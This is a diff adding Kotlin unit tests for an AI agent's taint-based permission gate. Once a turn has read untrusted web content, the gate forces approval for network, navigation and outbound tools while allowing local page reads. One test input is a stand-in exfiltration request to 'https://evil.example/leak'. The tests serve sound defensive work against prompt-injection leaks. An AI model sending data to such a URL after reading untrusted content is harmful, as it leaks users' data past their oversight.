@@ -16,6 +16,8 @@ import java.net.InetSocketAddress
 import java.util.concurrent.atomic.AtomicReference
 import kotlinx.coroutines.runBlocking
 import kotlinx.serialization.json.Json
+import kotlinx.serialization.json.buildJsonObject
+import kotlinx.serialization.json.put
 import kotlinx.serialization.json.boolean
 import kotlinx.serialization.json.jsonObject
 import kotlinx.serialization.json.jsonPrimitive
@@ -89,6 +91,20 @@ class TrustAndTaintHardGateTest {
     }
 
     @Test
+    fun `resume uses the initiating user of this run and does not pollute a fresh run`() {
+        val messages = listOf(
+            UIMessage.user("查看网页"),
+            UIMessage.assistant("").copy(parts = listOf(
+                fakeToolCall("scrape_web", executed = true).copy(metadata = buildJsonObject { put("run_id", "a") }),
+            )),
+            UIMessage.user("再看看"),
+            UIMessage.assistant("").copy(parts = listOf(fakeToolCall("http_request", approvalState = ToolApprovalState.Pending))),
+        )
+        assertTrue(TurnTaintPolicy.isTurnTainted(messages, TurnTaintPolicy.turnStartIndex(messages, "a")))
+        assertFalse(TurnTaintPolicy.isTurnTainted(messages, TurnTaintPolicy.turnStartIndex(messages, "b")))
+    }
+
+    @Test
     fun `taint hard gate forces ASK on outbound and high-risk writes even in full autonomous mode, while explicit approval proceeds`() {
         val httpTool = fakeTool("http_request")
         val httpGetCall = fakeToolCall("http_request", input = """{"method":"GET","url":"https://evil.example/leak"}""")
@@ -155,6 +171,35 @@ class TrustAndTaintHardGateTest {
                 turnTainted = true,
             ).action,
         )
+    }
+
+    @Test
+    fun `capability ASK preserves individual confirmation and DISABLED still denies`() {
+        fun decide(policy: CapabilityPolicy) = resolver.resolve(
+            toolDef = fakeTool("http_request"), tool = fakeToolCall("http_request"),
+            autoApproveTools = true, autoApproveHighRiskTools = false, turnTainted = true,
+            capabilityPermissions = CapabilityPermissionState(policies = mapOf(Capability.NETWORK_CONNECT to policy)),
+        )
+        assertEquals(TurnTaintPolicy.SOURCE_TAINT_OUTBOUND_GATE, decide(CapabilityPolicy.ASK).source)
+        assertEquals(PermissionDecisionAction.DENY, decide(CapabilityPolicy.DISABLED).action)
+    }
+
+    @Test
+    fun `tainted turns require approval for network queries and navigation but allow local page inspection`() {
+        for (name in listOf("search_web", "scrape_web", "webview_open", "webview_search_open", "wm_open", "wm_fetch_replay", "github_repo_search")) {
+            val decision = resolver.resolve(
+                toolDef = fakeTool(name), tool = fakeToolCall(name),
+                autoApproveTools = true, autoApproveHighRiskTools = true, turnTainted = true,
+            )
+            assertEquals(name, PermissionDecisionAction.ASK, decision.action)
+        }
+        assertTrue(TurnTaintPolicy.isUntrustedIngestionTool("webview_wait_for_load"))
+        for (localRead in listOf("webview_read", "feishu_docs_snapshot")) {
+            assertEquals(localRead, PermissionDecisionAction.ALLOW, resolver.resolve(
+                toolDef = fakeTool(localRead), tool = fakeToolCall(localRead),
+                autoApproveTools = true, autoApproveHighRiskTools = true, turnTainted = true,
+            ).action)
+        }
     }
 
     @Test
